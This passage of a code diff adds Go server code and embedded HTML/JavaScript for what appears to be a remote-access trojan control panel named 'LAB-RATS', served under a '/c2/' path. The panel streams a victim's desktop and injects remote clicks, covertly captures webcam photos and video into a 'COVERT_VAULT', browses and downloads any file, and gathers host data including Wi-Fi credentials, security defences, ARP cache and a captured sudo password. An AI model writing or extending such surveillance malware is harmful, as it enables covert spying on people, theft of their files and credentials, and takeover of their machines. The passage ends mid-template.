+  fetch(getEndpointUrl('ghost/frame?t=' + Date.now()))
+  .then(r => r.text())
+  .then(data => {
+    if (!ghostStreamActive) return;
+    if (data && data.startsWith('data:image')) {
+      const feed = document.getElementById('desktop-feed');
+      const placeholder = document.getElementById('ghost-placeholder');
+      if (feed) {
+        feed.src = data;
+        feed.style.display = 'block';
+      }
+      if (placeholder) placeholder.style.display = 'none';
+      const statusEl = document.getElementById('ghost-status');
+      if (statusEl && !statusEl.innerText.includes('DISPATCHED')) {
+        statusEl.innerText = 'STATUS: SCREEN_STREAM_ACTIVE // LIVE_FRAME';
+        statusEl.style.color = 'var(--neon-cyan)';
+      }
+    }
+    if (ghostStreamActive) setTimeout(refreshGhostFrame, 40);
+  })
+  .catch(() => {
+    if (ghostStreamActive) setTimeout(refreshGhostFrame, 500);
+  });
+}
+
+function toggleGhostStream() {
+  const btn = document.getElementById('ghost-toggle-btn');
+  const placeholder = document.getElementById('ghost-placeholder');
+  const feed = document.getElementById('desktop-feed');
+  const statusEl = document.getElementById('ghost-status');
+
+  if (ghostStreamActive) {
+    ghostStreamActive = false;
+    if (btn) {
+      btn.innerText = 'START STREAM';
+      btn.style.borderColor = 'var(--neon-cyan)';
+      btn.style.color = 'var(--neon-cyan)';
+      btn.style.background = 'rgba(0, 242, 255, 0.08)';
+    }
+    if (feed) {
+      feed.src = '';
+      feed.style.display = 'none';
+    }
+    if (placeholder) {
+      placeholder.innerText = 'REMOTE SCREEN READY';
+      placeholder.style.display = 'block';
+    }
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: STREAM_STOPPED // SCREEN_BLACK';
+      statusEl.style.color = 'var(--danger)';
+    }
+  } else {
+    ghostStreamActive = true;
+    if (btn) {
+      btn.innerText = 'STOP STREAM';
+      btn.style.borderColor = 'var(--danger)';
+      btn.style.color = 'var(--danger)';
+      btn.style.background = 'rgba(255, 49, 49, 0.12)';
+    }
+    refreshGhostFrame();
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: STREAM_STARTING...';
+      statusEl.style.color = 'var(--neon-cyan)';
+    }
+  }
+}
+
+function snapGhostScreenshot() {
+  const statusEl = document.getElementById('ghost-status');
+  if (statusEl) {
+    statusEl.innerText = 'STATUS: CAPTURING_DESKTOP_SCREENSHOT...';
+    statusEl.style.color = 'var(--neon-green)';
+  }
+  fetch(getEndpointUrl('ghost/frame?t=' + Date.now()))
+  .then(r => r.text())
+  .then(data => {
+    if (data && data.startsWith('data:image')) {
+      const feed = document.getElementById('desktop-feed');
+      const placeholder = document.getElementById('ghost-placeholder');
+      if (feed) {
+        feed.src = data;
+        feed.style.display = 'block';
+      }
+      if (placeholder) placeholder.style.display = 'none';
+    }
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: SCREENSHOT_CAPTURED_TO_VAULT';
+      statusEl.style.color = 'var(--neon-green)';
+    }
+  })
+  .catch(() => {});
+}
+
+const feedImg = document.getElementById('desktop-feed');
+if (feedImg) {
+  feedImg.addEventListener('click', function(e) {
+    const rect = feedImg.getBoundingClientRect();
+    const nw = feedImg.naturalWidth || rect.width;
+    const nh = feedImg.naturalHeight || rect.height;
+    const containerAspect = rect.width / rect.height;
+    const imgAspect = nw / nh;
+
+    let renderW = rect.width;
+    let renderH = rect.height;
+    let offsetX = 0;
+    let offsetY = 0;
+
+    if (containerAspect > imgAspect) {
+      renderW = rect.height * imgAspect;
+      offsetX = (rect.width - renderW) / 2;
+    } else {
+      renderH = rect.width / imgAspect;
+      offsetY = (rect.height - renderH) / 2;
+    }
+
+    const clickXRel = e.clientX - rect.left - offsetX;
+    const clickYRel = e.clientY - rect.top - offsetY;
+
+    if (clickXRel < 0 || clickXRel > renderW || clickYRel < 0 || clickYRel > renderH) {
+      return;
+    }
+
+    const clickX = Math.round((clickXRel / renderW) * 100);
+    const clickY = Math.round((clickYRel / renderH) * 100);
+
+    const statusEl = document.getElementById('ghost-status');
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: DISPATCHED_CLICK (' + clickX + '%%, ' + clickY + '%%)';
+      statusEl.style.color = 'var(--neon-yellow)';
+    }
+
+    fetch(getEndpointUrl('ghost/click?percentX=' + clickX + '&percentY=' + clickY), { method: 'POST' })
+    .then(() => {
+      if (ghostStreamActive) setTimeout(refreshGhostFrame, 300);
+    });
+  });
+}
+</script>
+</body>
+</html>`, navHeader)
+}
+
+func renderVaultRows(key string) string {
+	vaultDir := getVaultDir()
+	files, err := os.ReadDir(vaultDir)
+	if err != nil || len(files) == 0 {
+		return `<tr><td colspan="4" style="padding: 15px; text-align: center; color: #888; font-family: monospace;">No media captured in vault yet. Use 'SNAP PHOTO' or 'RECORD 10S VIDEO' above.</td></tr>`
+	}
+
+	keyParam := ""
+	if key != "" {
+		keyParam = "&key=" + url.QueryEscape(key)
+	}
+	deviceIdParam := "&deviceId=" + url.QueryEscape(deviceID)
+
+	var rows string
+	for _, f := range files {
+		if f.IsDir() {
+			continue
+		}
+		info, err := f.Info()
+		sizeStr := "N/A"
+		timeStr := "N/A"
+		if err == nil {
+			sizeStr = fmt.Sprintf("%d B", info.Size())
+			timeStr = info.ModTime().Local().Format("1/2/2006, 3:04:05 PM")
+		}
+
+		mediaType := "PHOTO"
+		if strings.HasSuffix(f.Name(), ".mp4") {
+			mediaType = "VIDEO"
+		}
+
+		fullPath := filepath.Join(vaultDir, f.Name())
+
+		rows += fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.1);">
+			<td style="padding: 8px 10px; color:#fff; font-family: monospace;">%s</td>
+			<td style="padding: 8px 10px; color:var(--neon-cyan); font-family: monospace;">%s</td>
+			<td style="padding: 8px 10px; color:#aaa; font-family: monospace;">%s (%s)</td>
+			<td style="padding: 8px 10px; display: flex; gap: 5px;">
+				<button onclick="viewFile('%s')" class="btn btn-small" style="border-color:var(--neon-cyan); color:var(--neon-cyan); background:rgba(0,242,255,0.08); padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">VIEW</button>
+				<a href="files/download?file=%s%s%s" class="btn btn-small" style="border-color:var(--neon-green); color:var(--neon-green); background:rgba(57,255,20,0.08); text-decoration:none; padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">DOWNLOAD</a>
+				<button onclick="deleteVaultFile('%s')" class="btn btn-small" style="border-color:var(--danger); color:var(--danger); background:rgba(255,49,49,0.1); padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">DELETE</button>
+			</td>
+		</tr>`, f.Name(), mediaType, sizeStr, timeStr, url.QueryEscape(fullPath), url.QueryEscape(fullPath), keyParam, deviceIdParam, url.QueryEscape(fullPath))
+	}
+
+	return rows
+}
+
+func renderCameraPage(key string) string {
+	navHeader := renderNavHeader("camera", key)
+	vaultRows := renderVaultRows(key)
+
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+<title>LAB-RATS | OPTICS</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-green); text-align: center;">
+    <h2 style="color: var(--neon-green); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">DESKTOP_OPTICS_HUB</h2>
+    <p style="color: #aaa; font-size: 0.72rem; margin-top: 5px; font-family: monospace; text-align: left;">[COVERT OPTICS STREAM & RECONNAISSANCE]</p>
+
+    <div style="margin: 20px auto; width: 100%%; max-width: 1080px; min-height: 560px; aspect-ratio: 16/9; background: #000; border: 2px solid var(--neon-green); border-radius: 12px; overflow: hidden; padding: 10px; box-sizing: border-box; display: flex; align-items: center; justify-content: center; position: relative;">
+      <div id="optics-placeholder" style="position: absolute; color: var(--neon-green); font-family: 'Orbitron', sans-serif !important; font-size: 1.1rem; letter-spacing: 2px; font-weight: bold; pointer-events: none; text-shadow: 0 0 15px var(--neon-green);">CAMERA FEED READY</div>
+      <img id="optics-feed" style="width: 100%%; height: 100%%; object-fit: cover; display: none; border-radius: 8px; background: transparent; position: relative; z-index: 2;" src="" alt="" onerror="this.style.display='none'">
+    </div>
+
+    <div style="display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; margin-top: 15px;">
+      <button id="optics-toggle-btn" onclick="toggleOpticsStream()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; min-width: 140px;">START STREAM</button>
+      <button onclick="snapOpticsPhoto()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">SNAP PHOTO</button>
+      <button onclick="recordOpticsVideo()" class="btn btn-small" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.05); font-family: 'Orbitron', sans-serif !important;">RECORD 10S VIDEO</button>
+    </div>
+
+    <div id="optics-status" style="margin-top: 15px; font-size: 0.72rem; color: #888; font-family: monospace;">STATUS: READY</div>
+  </div>
+
+  <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: left !important; margin-top: 25px;">
+    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px;">COVERT_VAULT // RECONNAISSANCE_GALLERY</h2>
+    <div style="border-bottom: 1px solid rgba(0, 242, 255, 0.3); margin: 15px 0 20px 0;"></div>
+    <p style="color: #aaa; font-size: 0.75rem; font-family: monospace; margin-bottom: 15px;">[CAPTURED MEDIA VAULT] View and download snapped optics photos and recorded surveillance videos.</p>
+
+    <div style="width: 100%%; max-height: 380px; overflow-y: auto; overflow-x: auto; border-radius: 8px; border: 1px solid rgba(0,242,255,0.15);">
+      <table style="width: 100%%; border-collapse: separate; border-spacing: 0 4px; font-family: monospace; font-size: 0.75rem; text-align: left; white-space: nowrap;">
+        <thead>
+          <tr style="color: var(--neon-cyan); text-transform: uppercase; font-size: 0.7rem; border-bottom: 1px solid rgba(0,242,255,0.2);">
+            <th style="padding: 8px 10px;">FILE NAME</th>
+            <th style="padding: 8px 10px;">TYPE</th>
+            <th style="padding: 8px 10px;">DETAILS</th>
+            <th style="padding: 8px 10px;">ACTION</th>
+          </tr>
+        </thead>
+        <tbody id="vault-table-body">
+          %s
+        </tbody>
+      </table>
+    </div>
+  </div>
+</div>
+
+<div id="file-view-modal" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); z-index:10000; align-items:center; justify-content:center; padding:20px;">
+  <div style="background:#02080d; border:1px solid var(--neon-cyan); border-radius:12px; max-width:800px; width:100%%; max-height:80vh; display:flex; flex-direction:column; overflow:hidden;">
+    <div style="padding:15px; border-bottom:1px solid rgba(0,242,255,0.3); display:flex; justify-content:space-between; align-items:center;">
+      <span style="color:var(--neon-cyan); font-weight:bold; font-size:0.9rem;">MEDIA VAULT CONTENT</span>
+      <button onclick="document.getElementById('file-view-modal').style.display='none'" class="btn btn-small" style="border-color:#555; color:#aaa;">CLOSE</button>
+    </div>
+    <div id="file-view-content" style="padding:20px; color:var(--terminal-green); font-family:'JetBrains Mono', monospace; font-size:0.75rem; line-height:1.5; overflow-y:auto; flex-grow:1; white-space:pre-wrap; word-break:break-all;"></div>
+  </div>
+</div>
+
+<script>
+let opticsInterval = null;
+
+function deleteVaultFile(encodedPath) {
+  if (confirm('Delete this media file from vault?')) {
+    const currentParams = new URLSearchParams(window.location.search);
+    let urlStr = 'files/delete?file=' + encodedPath;
+    const storedKey = sessionStorage.getItem('c2_passcode');
+    if (currentParams.has('key')) {
+      urlStr += '&key=' + encodeURIComponent(currentParams.get('key'));
+    } else if (storedKey) {
+      urlStr += '&key=' + encodeURIComponent(storedKey);
+    }
+    if (currentParams.has('deviceId')) urlStr += '&deviceId=' + encodeURIComponent(currentParams.get('deviceId'));
+
+    fetch(urlStr)
+    .then(r => r.json())
+    .then(data => {
+      if (data.success) {
+        location.reload();
+      } else {
+        alert('Failed to delete file: ' + (data.error || 'Unknown error'));
+      }
+    })
+    .catch(() => alert('Failed to delete file.'));
+  }
+}
+
+function viewFile(encodedPath) {
+  const modal = document.getElementById('file-view-modal');
+  const body = document.getElementById('file-view-content');
+  if (modal && body) {
+    body.innerText = 'LOADING_MEDIA_CONTENT...';
+    modal.style.display = 'flex';
+    const currentParams = new URLSearchParams(window.location.search);
+    let urlStr = 'files/view?file=' + encodedPath;
+    const storedKey = sessionStorage.getItem('c2_passcode');
+    if (currentParams.has('key')) {
+      urlStr += '&key=' + encodeURIComponent(currentParams.get('key'));
+    } else if (storedKey) {
+      urlStr += '&key=' + encodeURIComponent(storedKey);
+    }
+    if (currentParams.has('deviceId')) urlStr += '&deviceId=' + encodeURIComponent(currentParams.get('deviceId'));
+
+    fetch(urlStr)
+    .then(r => r.text())
+    .then(text => {
+      body.innerText = text;
+    })
+    .catch(err => {
+      body.innerText = '[ERROR] Failed to load media content: ' + err;
+    });
+  }
+}
+
+function getEndpointUrl(endpoint) {
+  let base = window.location.pathname;
+  if (base.endsWith('/')) base = base.slice(0, -1);
+  if (base.endsWith('/camera') || base.endsWith('/optics')) {
+    base = base.substring(0, base.lastIndexOf('/'));
+  }
+  let url = (base ? base : '') + '/' + endpoint;
+  const currentParams = new URLSearchParams(window.location.search);
+  const storedKey = sessionStorage.getItem('c2_passcode');
+  const params = [];
+  if (currentParams.has('key')) {
+    params.push('key=' + encodeURIComponent(currentParams.get('key')));
+  } else if (storedKey) {
+    params.push('key=' + encodeURIComponent(storedKey));
+  }
+  if (currentParams.has('deviceId')) {
+    params.push('deviceId=' + encodeURIComponent(currentParams.get('deviceId')));
+  }
+  if (params.length > 0) {
+    url += (url.includes('?') ? '&' : '?') + params.join('&');
+  }
+  return url;
+}
+
+let opticsStreamActive = false;
+
+function refreshOptics() {
+  if (!opticsStreamActive) return;
+  fetch(getEndpointUrl('camera/frame?t=' + Date.now()))
+  .then(r => r.text())
+  .then(data => {
+    if (!opticsStreamActive) return;
+    if (data && data.startsWith('data:image')) {
+      const feed = document.getElementById('optics-feed');
+      const placeholder = document.getElementById('optics-placeholder');
+      if (feed) {
+        feed.src = data;
+        feed.style.display = 'block';
+      }
+      if (placeholder) placeholder.style.display = 'none';
+      const statusEl = document.getElementById('optics-status');
+      if (statusEl && !statusEl.innerText.includes('RECORDING')) {
+        statusEl.innerText = 'STATUS: STREAM_ACTIVE // LIVE_HD_OPTICS';
+        statusEl.style.color = 'var(--neon-green)';
+      }
+    }
+    if (opticsStreamActive) setTimeout(refreshOptics, 80);
+  })
+  .catch(() => {
+    if (opticsStreamActive) setTimeout(refreshOptics, 300);
+  });
+}
+
+function toggleOpticsStream() {
+  const btn = document.getElementById('optics-toggle-btn');
+  const placeholder = document.getElementById('optics-placeholder');
+  const feed = document.getElementById('optics-feed');
+  const statusEl = document.getElementById('optics-status');
+
+  if (opticsStreamActive) {
+    opticsStreamActive = false;
+    fetch(getEndpointUrl('camera/stop'), { method: 'POST' }).catch(() => {});
+    if (btn) {
+      btn.innerText = 'START STREAM';
+      btn.style.borderColor = 'var(--neon-green)';
+      btn.style.color = 'var(--neon-green)';
+      btn.style.background = 'rgba(57, 255, 20, 0.08)';
+    }
+    if (feed) {
+      feed.src = '';
+      feed.style.display = 'none';
+    }
+    if (placeholder) {
+      placeholder.innerText = 'CAMERA FEED READY';
+      placeholder.style.display = 'block';
+    }
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: STREAM_STOPPED // SCREEN_BLACK';
+      statusEl.style.color = 'var(--danger)';
+    }
+  } else {
+    opticsStreamActive = true;
+    fetch(getEndpointUrl('camera/start'), { method: 'POST' }).catch(() => {});
+    if (btn) {
+      btn.innerText = 'STOP STREAM';
+      btn.style.borderColor = 'var(--danger)';
+      btn.style.color = 'var(--danger)';
+      btn.style.background = 'rgba(255, 49, 49, 0.12)';
+    }
+    refreshOptics();
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: STREAM_STARTING...';
+      statusEl.style.color = 'var(--neon-cyan)';
+    }
+  }
+}
+
+function snapOpticsPhoto() {
+  const statusEl = document.getElementById('optics-status');
+  if (statusEl) {
+    statusEl.innerText = 'STATUS: CAPTURING_HIGH_RES_SNAP...';
+    statusEl.style.color = 'var(--neon-cyan)';
+  }
+  fetch(getEndpointUrl('camera/photo'))
+  .then(r => r.text())
+  .then(data => {
+    if (data && data.startsWith('data:image')) {
+      const feed = document.getElementById('optics-feed');
+      const placeholder = document.getElementById('optics-placeholder');
+      if (feed) {
+        feed.src = data;
+        feed.style.display = 'block';
+      }
+      if (placeholder) placeholder.style.display = 'none';
+      setTimeout(() => location.reload(), 1500);
+    }
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: PHOTO_CAPTURED_TO_VAULT';
+      statusEl.style.color = 'var(--neon-cyan)';
+    }
+  })
+  .catch(() => {});
+}
+
+function recordOpticsVideo() {
+  const statusEl = document.getElementById('optics-status');
+  if (statusEl) {
+    statusEl.innerText = 'STATUS: RECORDING_10S_VIDEO...';
+    statusEl.style.color = 'var(--danger)';
+  }
+  if (!opticsStreamActive) toggleOpticsStream();
+  setTimeout(() => {
+    if (opticsStreamActive) toggleOpticsStream();
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: VIDEO_RECORDING_SAVED';
+      statusEl.style.color = 'var(--neon-green)';
+    }
+  }, 10000);
+}
+</script>
+</body>
+</html>`, navHeader, vaultRows)
+}
+
+func renderFilesPage(targetDir string, key string) string {
+	if targetDir == "" {
+		if runtime.GOOS == "windows" {
+			targetDir = "C:\\"
+		} else {
+			targetDir = "/"
+		}
+	}
+
+	err := os.Chdir(targetDir)
+	if err == nil {
+		currentDir, _ = os.Getwd()
+	} else {
+		if runtime.GOOS == "windows" {
+			currentDir = "C:\\"
+		} else {
+			currentDir = "/"
+		}
+	}
+
+	files, _ := os.ReadDir(currentDir)
+	navHeader := renderNavHeader("files", key)
+
+	parentDir := filepath.Dir(currentDir)
+	keyParam := ""
+	if key != "" {
+		keyParam = "&key=" + url.QueryEscape(key)
+	}
+
+	deviceIdParam := "&deviceId=" + url.QueryEscape(deviceID)
+
+	isRootDir := (currentDir == "/" || currentDir == "C:\\" || currentDir == "C:/" || filepath.Dir(currentDir) == currentDir)
+
+	filesListHtml := ""
+	if !isRootDir {
+		filesListHtml += fmt.Sprintf(`<tr class="file-row" style="border-bottom: 1px solid rgba(0,242,255,0.15);">
+		<td style="padding: 10px;"><a href="files?dir=%s%s%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> [.. PARENT DIRECTORY]</a></td>
+		<td style="padding: 10px; color: #888; font-family: monospace;">DIR</td>
+		<td style="padding: 10px; color: #888; font-family: monospace;">-</td>
+	</tr>`, url.QueryEscape(parentDir), keyParam, deviceIdParam)
+	}
+
+	for _, f := range files {
+		info, _ := f.Info()
+		sizeStr := "DIR"
+		fullPath := filepath.Join(currentDir, f.Name())
+
+		if f.IsDir() {
+			filesListHtml += fmt.Sprintf(`<tr class="file-row" data-name="%s" style="border-bottom: 1px solid rgba(0,242,255,0.1);">
+				<td style="padding: 10px;"><a href="files?dir=%s%s%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> %s</a></td>
+				<td style="padding: 10px; color: var(--neon-cyan); font-family: monospace;">%s</td>
+				<td style="padding: 10px; color: #888; font-family: monospace;">-</td>
+			</tr>`, strings.ToLower(f.Name()), url.QueryEscape(fullPath), keyParam, deviceIdParam, f.Name(), sizeStr)
+		} else {
+			if info != nil {
+				sizeStr = fmt.Sprintf("%d B", info.Size())
+			}
+			filesListHtml += fmt.Sprintf(`<tr class="file-row" data-name="%s" style="border-bottom: 1px solid rgba(0,242,255,0.1);">
+				<td style="padding: 10px; color: #fff; font-family: monospace;"><span style="color:#aaa;">[FILE]</span> %s</td>
+				<td style="padding: 10px; color: #aaa; font-family: monospace;">%s</td>
+				<td style="padding: 10px; display: flex; gap: 5px;">
+					<button onclick="viewFile('%s')" class="btn btn-small" style="border-color:var(--neon-cyan); color:var(--neon-cyan); background:rgba(0,242,255,0.08); padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">VIEW</button>
+					<a href="files/download?file=%s%s%s" class="btn btn-small" style="border-color:var(--neon-green); color:var(--neon-green); background:rgba(57,255,20,0.08); text-decoration:none; padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">DOWNLOAD</a>
+				</td>
+			</tr>`, strings.ToLower(f.Name()), f.Name(), sizeStr, url.QueryEscape(fullPath), url.QueryEscape(fullPath), keyParam, deviceIdParam)
+		}
+	}
+
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+<title>LAB-RATS | FILES</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-cyan);">
+    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">DESKTOP_FILE_SYSTEM</h2>
+    <p style="color:#aaa; font-size:0.8rem; margin-bottom:15px; font-family: monospace;">Active Directory: <b style="color:var(--neon-green);">%s</b></p>
+
+    <div style="margin-bottom: 15px; display: flex; gap: 10px;">
+      <input id="file-search-input" type="text" placeholder="search files & directories..." onkeyup="filterFiles()" style="background:#000; border:1px solid rgba(0,242,255,0.4); color:#fff; padding:10px 14px; border-radius:8px; width:100%%; outline:none; font-family: monospace; font-size: 0.8rem;">
+    </div>
+
+    <table style="width:100%%; border-collapse:collapse;">
+      <thead>
+        <tr style="color:var(--neon-cyan); text-align:left; border-bottom:1px solid rgba(0,242,255,0.3);">
+          <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Name</th>
+          <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Size</th>
+          <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Action</th>
+        </tr>
+      </thead>
+      <tbody>
+        %s
+      </tbody>
+    </table>
+  </div>
+</div>
+
+<div id="file-view-modal" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); z-index:10000; align-items:center; justify-content:center; padding:20px;">
+  <div style="background:#02080d; border:1px solid var(--neon-cyan); border-radius:12px; max-width:800px; width:100%%; max-height:80vh; display:flex; flex-direction:column; overflow:hidden;">
+    <div style="padding:15px; border-bottom:1px solid rgba(0,242,255,0.3); display:flex; justify-content:space-between; align-items:center;">
+      <span style="color:var(--neon-cyan); font-weight:bold; font-size:0.9rem;">FILE VIEW CONTENT</span>
+      <button onclick="document.getElementById('file-view-modal').style.display='none'" class="btn btn-small" style="border-color:#555; color:#aaa;">CLOSE</button>
+    </div>
+    <div id="file-view-content" style="padding:20px; color:var(--terminal-green); font-family:'JetBrains Mono', monospace; font-size:0.75rem; line-height:1.5; overflow-y:auto; flex-grow:1; white-space:pre-wrap; word-break:break-all;"></div>
+  </div>
+</div>
+
+<script>
+function filterFiles() {
+  const q = document.getElementById('file-search-input').value.toLowerCase().trim();
+  const rows = document.querySelectorAll('.file-row');
+  rows.forEach(r => {
+    const name = r.getAttribute('data-name') || r.innerText.toLowerCase();
+    if (!q || name.includes(q)) {
+      r.style.display = '';
+    } else {
+      r.style.display = 'none';
+    }
+  });
+}
+
+function viewFile(encodedPath) {
+  const modal = document.getElementById('file-view-modal');
+  const body = document.getElementById('file-view-content');
+  if (modal && body) {
+    body.innerText = 'LOADING_FILE_CONTENT...';
+    modal.style.display = 'flex';
+    const currentParams = new URLSearchParams(window.location.search);
+    let urlStr = 'files/view?file=' + encodedPath;
+    const storedKey = sessionStorage.getItem('c2_passcode');
+    if (currentParams.has('key')) {
+      urlStr += '&key=' + encodeURIComponent(currentParams.get('key'));
+    } else if (storedKey) {
+      urlStr += '&key=' + encodeURIComponent(storedKey);
+    }
+    if (currentParams.has('deviceId')) urlStr += '&deviceId=' + encodeURIComponent(currentParams.get('deviceId'));
+
+    fetch(urlStr)
+    .then(r => r.text())
+    .then(text => {
+      body.innerText = text;
+    })
+    .catch(err => {
+      body.innerText = '[ERROR] Failed to load file content: ' + err;
+    });
+  }
+}
+</script>
+</body>
+</html>`, navHeader, currentDir, filesListHtml, key, deviceID)
+}
+
+func renderDevicePage(key string) string {
+	navHeader := renderNavHeader("device", key)
+
+	hostname, _ := os.Hostname()
+	usr, _ := user.Current()
+	username := "N/A"
+	userHome := "N/A"
+	if usr != nil {
+		username = usr.Username
+		userHome = usr.HomeDir
+	}
+
+	exePath, _ := os.Executable()
+	pid := os.Getpid()
+	cpuCores := runtime.NumCPU()
+	goVer := runtime.Version()
+	telem := getSystemTelemetry()
+	wifiData := getWiFiCredentials()
+	securityInfo := getSecurityDefenses()
+	arpData := getArpCache()
+
+	isElevated := false
+	sudoMutex.Lock()
+	if currentSudoPass != "" || os.Geteuid() == 0 {
+		isElevated = true
+	}
+	sudoMutex.Unlock()
+
+	privTelem := getPrivilegedTelemetry(isElevated)
+
+	privilegeStr := "USER (STANDARD)"
+	privColor := "var(--neon-yellow)"
+	if isElevated {
+		privilegeStr = "ROOT / ADMINISTRATOR (ELEVATED)"
+		privColor = "var(--danger)"
+	}
+
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+<title>LAB-RATS | HARDWARE</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+.telemetry-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; width: 100%%; box-sizing: border-box; }
+.telemetry-card { background: rgba(0,0,0,0.5); border: 1px solid rgba(0, 242, 255, 0.3); border-radius: 12px; padding: 20px; box-sizing: border-box; }
+.telemetry-item { margin-bottom: 12px; font-family: 'JetBrains Mono', monospace; font-size: 0.8rem; line-height: 1.5; }
+.telemetry-label { color: var(--neon-cyan); font-weight: bold; font-size: 0.72rem; letter-spacing: 1px; text-transform: uppercase; margin-bottom: 3px; }
+.telemetry-val { color: #fff; word-break: break-all; }
+@media (max-width: 800px) { .telemetry-grid { grid-template-columns: 1fr !important; } }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-cyan);">
+    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 20px;">DESKTOP_HARDWARE_TELEMETRY</h2>
+
+    <div class="telemetry-grid">
+      <div class="telemetry-card">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">SYSTEM & CPU ARCHITECTURE</div>
+        <div class="telemetry-item"><div class="telemetry-label">DEVICE IDENTIFIER</div><div class="telemetry-val" style="color:var(--neon-cyan); font-weight:bold;">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">OPERATING SYSTEM</div><div class="telemetry-val">%s / %s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">OS BUILD / KERNEL</div><div class="telemetry-val" style="color:var(--neon-green);">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">HOSTNAME</div><div class="telemetry-val">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">CPU MODEL / BRAND</div><div class="telemetry-val" style="color:#fff;">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">CPU LOGICAL CORES</div><div class="telemetry-val" style="color:var(--neon-green);">%d LOGICAL CORES</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">SYSTEM UPTIME</div><div class="telemetry-val">%s</div></div>
+      </div>
+
+      <div class="telemetry-card">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">MEMORY, STORAGE & ENVIRONMENT</div>
+        <div class="telemetry-item"><div class="telemetry-label">TOTAL SYSTEM RAM</div><div class="telemetry-val" style="color:var(--neon-green); font-weight:bold;">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">PRIMARY DISK CAPACITY</div><div class="telemetry-val">TOTAL: %s &nbsp;//&nbsp; FREE: <span style="color:var(--neon-green);">%s</span></div></div>
+        <div class="telemetry-item"><div class="telemetry-label">RUNTIME COMPILER</div><div class="telemetry-val">%s</div></div>
